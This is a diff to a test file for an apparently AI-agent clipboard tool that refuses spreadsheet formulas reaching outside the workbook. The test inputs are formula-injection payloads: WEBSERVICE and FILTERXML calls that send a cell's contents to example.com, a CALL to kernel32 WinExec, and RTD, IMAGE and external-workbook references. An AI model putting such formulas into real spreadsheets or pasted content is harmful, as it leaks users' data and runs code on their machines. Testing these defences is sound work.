@@ -749,7 +749,7 @@ describe("windows no agent may read or work, and consoles", () => {
   // The clipboard tool refuses such a formula itself, so it cannot be pasted later by a control of
   // any name, or after a menu was opened with a harmless clipboard (15/1.1). Never quoted back.
   test("the clipboard tool does not take a formula that reaches outside the workbook", () => {
-    for (const text of ['=WEBSERVICE("https://example.com/?"&A1)', 'notes\n=FILTERXML("https://example.com/",A1)', 'WEBSERVICE("https://example.com/")', "=W", '+CALL("kernel32","WinExec","JCJ","calc",0)']) {
+    for (const text of ['=WEBSERVICE("https://example.com/?"&A1)', 'notes\n=FILTERXML("https://example.com/",A1)', "=W", '+CALL("kernel32","WinExec","JCJ","calc",0)', '  @IMAGE("https://example.com/a.png")', 'name\t=WEBSERVICE("https://example.com/")\tnext', "-1+RTD(\"x\",,\"y\")", "a\r\n=sum(A1)+web", "=\\\\server\\share\\[book.xlsx]Sheet1!A1"]) {
       let said = "taken";
       try {
         refuseOnClipboard(text);
@@ -760,6 +760,11 @@ describe("windows no agent may read or work, and consoles", () => {
       expect(said).not.toContain("example.com");
     }
     for (const text of ["=SUM(A1:A3)", "hello", "", "a web service, called from the shop"]) expect(() => refuseOnClipboard(text)).not.toThrow();
+    // Code that only calls a function of such a name is no formula when pasted (16/1.3).
+    const code = ["transform: translate(-50%, -50%);", "exec(open('setup.py').read())", "EXEC(@sql)", "CALL(proc_name)", 'img = image("a.png")', "rtd(x)", "x = -call(y)", "const picture = new Image(200, 100);", "  webservice(url)\n  translate(x)", 'WEBSERVICE("https://example.com/")'];
+    // A line that starts with a sign is a formula, though: "-- py(x)" is =--PY(x).
+    expect(() => refuseOnClipboard("-- py(x)")).toThrow(/would be a spreadsheet formula/);
+    for (const text of code) expect([text, (() => { try { refuseOnClipboard(text); return "taken"; } catch (err) { return (err as Error).message; } })()]).toEqual([text, "taken"]);
   });
 
   test("a paste into a spreadsheet is refused when the clipboard cannot be read", async () => {
